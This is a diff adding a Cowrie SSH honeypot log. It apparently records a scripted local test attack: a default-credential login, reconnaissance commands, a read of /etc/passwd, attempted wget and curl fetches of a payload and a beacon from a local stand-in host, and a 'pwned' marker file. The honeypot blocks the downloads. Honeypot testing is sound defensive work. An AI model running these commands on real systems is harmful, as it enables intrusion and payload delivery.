@@ -1,0 +1,60 @@
+2026-12-23T17:27:01.232889Z [cowrie.core.config#info] Reading configuration from ['etc/cowrie.cfg']
+2026-12-23T17:27:01.747529Z [cowrie.plugin#info] Python Version 3.13.2 (v3.13.2:4f8bb3947cf, Feb  4 2025, 11:51:10) [Clang 15.0.0 (clang-1500.3.9.4)]
+2026-12-23T17:27:01.747564Z [cowrie.plugin#info] Twisted Version 26.10.0
+2026-12-23T17:27:01.747577Z [cowrie.plugin#info] Cowrie Version 3.1.13
+2026-12-23T17:27:01.747586Z [cowrie.plugin#info] Sensor UUID: 107f858e-fef6-11f1-8d56-d0817ab67f30
+2026-12-23T17:27:01.752477Z [cowrie.core.output#info] Loaded output engine: jsonlog
+2026-12-23T17:27:01.755092Z [twisted.scripts._twistd_unix.UnixAppLogger#info] twistd 26.10.0 (/private/tmp/honeypot-venv/cowrie/bin/python 3.13.2) starting up.
+2026-12-23T17:27:01.755209Z [twisted.scripts._twistd_unix.UnixAppLogger#info] reactor class: twisted.internet.selectreactor.SelectReactor.
+2026-12-23T17:27:01.765419Z [-] CowrieSSHFactory starting on 2222
+2026-12-23T17:27:01.767382Z [cowrie.ssh.factory.CowrieSSHFactory#info] Starting factory <cowrie.ssh.factory.CowrieSSHFactory object at 0x10693a120>
+2026-12-23T17:27:01.802482Z [twisted.logger._global#warn] /private/tmp/honeypot-venv/cowrie/lib/python3.13/site-packages/twisted/conch/ssh/keys.py:979: cryptography.utils.CryptographyDeprecationWarning: DSA is deprecated and support will be removed in a future release. Use a more modern signature algorithm.
+2026-12-23T17:27:01.863917Z [twisted.logger._global#warn] /private/tmp/honeypot-venv/cowrie/lib/python3.13/site-packages/twisted/conch/ssh/keys.py:1049: cryptography.utils.CryptographyDeprecationWarning: DSA is deprecated and support will be removed in a future release. Use a more modern signature algorithm.
+2026-12-23T17:27:01.877944Z [twisted.logger._global#warn] /private/tmp/honeypot-venv/cowrie/lib/python3.13/site-packages/twisted/conch/ssh/keys.py:1174: cryptography.utils.CryptographyDeprecationWarning: DSA is deprecated and support will be removed in a future release. Use a more modern signature algorithm.
+2026-12-23T17:27:01.879019Z [twisted.logger._global#warn] /private/tmp/honeypot-venv/cowrie/lib/python3.13/site-packages/twisted/conch/ssh/keys.py:1182: cryptography.utils.CryptographyDeprecationWarning: DSA is deprecated and support will be removed in a future release. Use a more modern signature algorithm.
+2026-12-23T17:27:01.887597Z [cowrie.ssh.factory.CowrieSSHFactory#info] Ready to accept SSH connections
+2026-12-23T17:27:16.812919Z [ssh,cbfbf00a535f,127.0.0.1] New connection: 127.0.0.1:56433 (127.0.0.1:2222) [session: cbfbf00a535f]
+2026-12-23T17:27:16.814907Z [ssh,cbfbf00a535f,127.0.0.1] Remote SSH version: SSH-2.0-paramiko_5.1.0
+2026-12-23T17:27:16.818948Z [ssh,cbfbf00a535f,127.0.0.1] SSH client hassh fingerprint: 4c94058d5e9e31659879f79fd5b46084
+2026-12-23T17:27:16.861528Z [ssh,cbfbf00a535f,127.0.0.1] login attempt [root/123456] failed
+2026-12-23T17:27:18.172987Z [ssh,bfa68112452e,127.0.0.1] New connection: 127.0.0.1:56435 (127.0.0.1:2222) [session: bfa68112452e]
+2026-12-23T17:27:18.175049Z [ssh,bfa68112452e,127.0.0.1] Remote SSH version: SSH-2.0-paramiko_5.1.0
+2026-12-23T17:27:18.179507Z [ssh,bfa68112452e,127.0.0.1] SSH client hassh fingerprint: 4c94058d5e9e31659879f79fd5b46084
+2026-12-23T17:27:18.188184Z [ssh,bfa68112452e,127.0.0.1] login attempt [admin/admin] succeeded
+2026-12-23T17:27:18.189995Z [HoneyPotSSHTransport,1,127.0.0.1] Initialized emulated server as architecture: linux-x64-lsb
+2026-12-23T17:27:18.195268Z [HoneyPotSSHTransport,1,127.0.0.1] channel open
+2026-12-23T17:27:18.196875Z [SSHChannel session (0) on SSHService b'ssh-connection' on HoneyPotSSHTransport,1,127.0.0.1] Handling pty request: b'vt100' (40, 120, 0, 0)
+2026-12-23T17:27:18.433206Z [ssh,bfa68112452e,127.0.0.1] Terminal Size: 120 40
+2026-12-23T17:27:18.434442Z [SSHChannel session (0) on SSHService b'ssh-connection' on HoneyPotSSHTransport,1,127.0.0.1] requesting shell
+2026-12-23T17:27:19.594003Z [ssh,bfa68112452e,127.0.0.1] CMD: whoami
+2026-12-23T17:27:19.602753Z [HoneyPotSSHTransport,1,127.0.0.1] Command found: whoami 
+2026-12-23T17:27:20.940884Z [ssh,bfa68112452e,127.0.0.1] CMD: uname -a
+2026-12-23T17:27:20.944032Z [HoneyPotSSHTransport,1,127.0.0.1] Command found: uname -a
+2026-12-23T17:27:22.139192Z [ssh,bfa68112452e,127.0.0.1] CMD: id
+2026-12-23T17:27:22.140195Z [HoneyPotSSHTransport,1,127.0.0.1] Command found: id 
+2026-12-23T17:27:23.342787Z [ssh,bfa68112452e,127.0.0.1] CMD: ls -la
+2026-12-23T17:27:23.343672Z [HoneyPotSSHTransport,1,127.0.0.1] Command found: ls -la
+2026-12-23T17:27:24.698373Z [ssh,bfa68112452e,127.0.0.1] CMD: cat /etc/passwd
+2026-12-23T17:27:24.699612Z [HoneyPotSSHTransport,1,127.0.0.1] Command found: cat /etc/passwd
+2026-12-23T17:27:25.900414Z [ssh,bfa68112452e,127.0.0.1] CMD: wget http://127.0.0.1:9999/payload.sh
+2026-12-23T17:27:25.901258Z [HoneyPotSSHTransport,1,127.0.0.1] Command found: wget http://127.0.0.1:9999/payload.sh
+2026-12-23T17:27:25.902230Z [HoneyPotSSHTransport,1,127.0.0.1] Attempt to access blocked network address
+2026-12-23T17:27:25.903483Z [ssh,bfa68112452e,127.0.0.1] Attempt to download file(s) from URL (http://127.0.0.1:9999/payload.sh) failed: address not allowed
+2026-12-23T17:27:27.102035Z [ssh,bfa68112452e,127.0.0.1] CMD: curl http://127.0.0.1:9999/beacon
+2026-12-23T17:27:27.103109Z [HoneyPotSSHTransport,1,127.0.0.1] Command found: curl http://127.0.0.1:9999/beacon
+2026-12-23T17:27:27.104060Z [HoneyPotSSHTransport,1,127.0.0.1] Attempt to access blocked network address
+2026-12-23T17:27:27.105147Z [ssh,bfa68112452e,127.0.0.1] Attempt to download file(s) from URL (http://127.0.0.1:9999/beacon) failed: address not allowed
+2026-12-23T17:27:28.297431Z [ssh,bfa68112452e,127.0.0.1] CMD: echo pwned > /tmp/owned.txt
+2026-12-23T17:27:28.300665Z [HoneyPotSSHTransport,1,127.0.0.1] Command found: echo pwned
+2026-12-23T17:27:29.488142Z [ssh,bfa68112452e,127.0.0.1] CMD: exit
+2026-12-23T17:27:29.489439Z [HoneyPotSSHTransport,1,127.0.0.1] Command found: exit 
+2026-12-23T17:27:29.490683Z [HoneyPotSSHTransport,1,127.0.0.1] exitCode: 0
+2026-12-23T17:27:29.492751Z [ssh,bfa68112452e,127.0.0.1] Closing TTY Log: var/lib/cowrie/tty/c664d927fcf7d58597498c25ea4b4ab29394c4b4c78ff7ba88bfc3231fbcd13a after 11057 milliseconds
+2026-12-23T17:27:29.493406Z [HoneyPotSSHTransport,1,127.0.0.1] sending close 0
+2026-12-23T17:27:29.495219Z [HoneyPotSSHTransport,1,127.0.0.1] remote close
+2026-12-23T17:27:31.186020Z [HoneyPotSSHTransport,1,127.0.0.1] avatar admin logging out, used 0.055 seconds of CPU time
+2026-12-23T17:27:31.205199Z [ssh,bfa68112452e,127.0.0.1] Saved redir contents with SHA-256 1060092d1ce0ae5ca5ac11bc1d078c5fa9e263f3fb6c736293a5dbb018e59258 to var/lib/cowrie/downloads/1060092d1ce0ae5ca5ac11bc1d078c5fa9e263f3fb6c736293a5dbb018e59258
+2026-12-23T17:27:31.205651Z [HoneyPotSSHTransport,1,127.0.0.1] connection lost
+2026-12-23T17:27:31.206710Z [ssh,bfa68112452e,127.0.0.1] Connection lost after 13032 milliseconds
+2026-12-23T17:27:31.207334Z [HoneyPotSSHTransport,0,127.0.0.1] connection lost
+2026-12-23T17:27:31.208404Z [ssh,cbfbf00a535f,127.0.0.1] Connection lost after 14394 milliseconds
